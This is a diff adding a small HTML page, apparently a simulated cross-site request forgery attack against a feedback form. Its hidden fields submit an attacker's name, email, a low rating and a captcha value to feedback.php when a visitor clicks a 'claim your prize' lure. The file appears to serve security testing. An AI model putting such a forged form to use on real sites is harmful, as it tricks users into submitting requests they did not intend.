@@ -1,0 +1,17 @@
+<!DOCTYPE html>
+<html lang="ms">
+<head>
+    <meta charset="UTF-8">
+    <title>Simulasi Borang Palsu</title>
+</head>
+<body>
+    <!-- Borang ini sengaja tidak mempunyai token CSRF. -->
+    <form method="post" action="feedback.php">
+        <input type="hidden" name="name" value="Penyerang">
+        <input type="hidden" name="email" value="attacker@example.com">
+        <input type="hidden" name="rating" value="1">
+        <input type="hidden" name="captcha" value="1">
+        <button type="submit">Tuntut hadiah anda</button>
+    </form>
+</body>
+</html>
